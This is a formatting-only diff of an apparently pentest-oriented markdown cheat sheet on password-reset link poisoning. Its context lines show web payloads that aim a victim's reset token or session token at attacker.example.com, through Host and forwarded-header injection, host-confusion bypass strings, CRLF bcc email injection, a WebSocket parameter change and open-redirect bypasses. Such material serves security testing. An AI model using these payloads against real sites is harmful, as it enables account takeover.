@@ -7,7 +7,7 @@ Attacker manipulates reset/magic link generation → token sent to attacker-cont
 Eight vectors:
 
 | Variant | Injection Point | Method |
-| ---------|----------------|--------|
+| --------- | ---------------- | -------- |
 | 1 | `Host` header | Replace / suffix bypass / missing regex anchor |
 | 2 | `X-Forwarded-Host` / alternative headers | Header override |
 | 3 | `Referer` header | Replace with attacker URL |
@@ -53,6 +53,7 @@ email=victim@target.example.com
 ```
 
 Other bypass chars:
+
 ```text
 attacker.example.com@target.example.com
 target.example.com.attacker.example.com
@@ -86,6 +87,7 @@ email=victim@target.example.com
 ```
 
 Full list (inject one at a time):
+
 ```
 X-Forwarded-Host: attacker.example.com
 X-Host: attacker.example.com
@@ -142,6 +144,7 @@ Content-Type: application/json
 ```
 
 Common parameter names:
+
 ```
 resetPasswordUrl, callback_url, redirect_uri, return_url, next, returnTo, successUrl, continueUrl
 ```
@@ -167,11 +170,13 @@ email=victim@target.example.com%0A%0Dbcc:attacker@attacker.example.com
 ## Variant 5: WebSocket Parameter Injection
 
 Original message:
+
 ```json
 ["victim@target.example.com", "https://target.example.com/login"]
 ```
 
 Modified:
+
 ```json
 ["victim@target.example.com", "https://attacker.example.com"]
 ```
@@ -200,6 +205,7 @@ Location: http://attacker.example.com/authorize-token?token=VICTIM_SESSION_TOKEN
 ```
 
 Open redirect bypass patterns:
+
 ```
 redirectedFrom=http://attacker.example.com
 redirectedFrom=https://target.example.com.attacker.example.com
